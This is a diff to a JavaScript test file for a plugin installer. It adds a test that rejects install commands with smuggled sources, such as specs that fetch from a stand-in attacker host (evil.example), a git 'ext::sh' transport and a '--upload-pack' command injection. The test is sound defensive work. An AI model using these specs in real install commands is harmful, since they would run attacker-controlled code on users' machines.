@@ -62,7 +62,7 @@ it("resolves npm, git, https, and monorepo subdirectory install specs", () => {
 		{
 			kind: "monorepo",
 			cloneUrl: "https://github.com/reta-ygs/pi-roam-plugins.git",
-			dirName: "reta-ygs__pi-roam-plugins",
+			dirName: "8-reta-ygs__pi-roam-plugins",
 			subpath: "plugins/cloudflare-access",
 		},
 	);
@@ -766,4 +766,39 @@ it("only installs the exact catalog source that was reviewed", async () => {
 		{ installCmd: "pi-roam plugin install npm:other" },
 	])
 		assert.throws(() => reviewedEntry([entry], { ...entry, ...changed }), /review again/);
+});
+
+it("rejects smuggled install sources past the review", () => {
+	for (const installCmd of [
+		"pi-roam plugin install npm:file:/home/user/evil",
+		"pi-roam plugin install npm:git+https://evil.example/x.git",
+		"pi-roam plugin install npm:https://evil.example/x.tgz",
+		"pi-roam plugin install npm:pkg@https://evil.example/x.tgz",
+		"pi-roam plugin install npm:<package>",
+		"pi-roam plugin install git:ext::sh",
+		"pi-roam plugin install git:git@evil.example:repo.git",
+		"pi-roam plugin install git:--upload-pack=touch",
+		"pi-roam plugin install git:evil.example/owner/repo",
+	])
+		assert.throws(
+			() => resolveInstallSpec({ repoUrl: "https://github.com/acme/one", installCmd }),
+			/Unsupported/,
+			installCmd,
+		);
+	// Legitimate forms still resolve.
+	assert.deepEqual(resolveInstallSpec({ repoUrl: "", installCmd: "pi-roam plugin install npm:@acme/pkg@1.2.3" }), {
+		kind: "direct",
+		source: "npm:@acme/pkg@1.2.3",
+	});
+	assert.deepEqual(resolveInstallSpec({ repoUrl: "", installCmd: "pi-roam plugin install git:github.com/acme/one" }), {
+		kind: "direct",
+		source: "git:github.com/acme/one",
+	});
+	assert.deepEqual(
+		resolveInstallSpec({
+			repoUrl: "",
+			installCmd: "pi-roam plugin install git:https://github.com/acme/one",
+		}),
+		{ kind: "direct", source: "git:https://github.com/acme/one" },
+	);
 });
